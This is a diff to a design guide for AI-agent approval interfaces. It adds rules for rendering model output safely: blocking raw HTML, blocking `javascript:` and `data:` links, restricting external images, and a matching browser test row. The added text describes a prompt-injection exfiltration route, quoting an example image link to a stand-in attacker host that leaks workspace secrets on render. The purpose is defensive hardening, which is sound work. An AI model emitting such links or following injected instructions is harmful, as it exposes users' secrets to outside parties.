@@ -32,7 +32,7 @@ Binary approve/deny modals on every call create rubber-stamp fatigue. Match fric
 
 - **Show the exact payload:** display structured tables or diffs of what will change (target, current value, proposed value, affected scope).
 - **Allow inline payload editing:** where safe, let users adjust proposed parameters or arguments right inside the approval card before confirming, instead of denying and re-prompting.
-- **Treat model output as untrusted data:** escape tool arguments, generated text and diffs; never auto-execute embedded links or instructions from untrusted content.
+- **Treat model output as untrusted data:** escape tool arguments, generated text and diffs; never auto-execute embedded links or instructions from untrusted content. In rendered Markdown, disallow raw HTML, allowlist link URL schemes (`https:`, `mailto:`; block `javascript:` and `data:`), block or CSP-restrict external Markdown images (`img-src 'self'` or click-to-load proxy) so prompt-injected `![](https://attacker.example/leak?...)` cannot exfiltrate workspace secrets on render, and disable auto-unfurling of model-emitted URLs.
 
 ## 4. Live tool visibility, progressive disclosure and streaming scroll
 
@@ -74,4 +74,4 @@ Walk one multi-step agent flow in a real browser and verify each row:
 | Approval card shows exact payload and edits cleanly | inspect diff/table, edit a proposed field inline, confirm denied/canceled state preserves work |
 | Rewind restores cleanly from the conversation | trigger turn rewind and verify both artifacts and active context reset clearly |
 | Context chips communicate scope | pin and remove `@` chips; confirm implicit context reads differently from pinned items |
-| Untrusted content renders safely | feed markup-like strings into tool outputs and approval arguments; confirm escaping |
+| Untrusted content renders safely | feed markup, `javascript:`/`data:` links, and external `![](https://...)` images into tool outputs and approval arguments; confirm escaping, scheme blocking, no image fetch and no auto-unfurl |
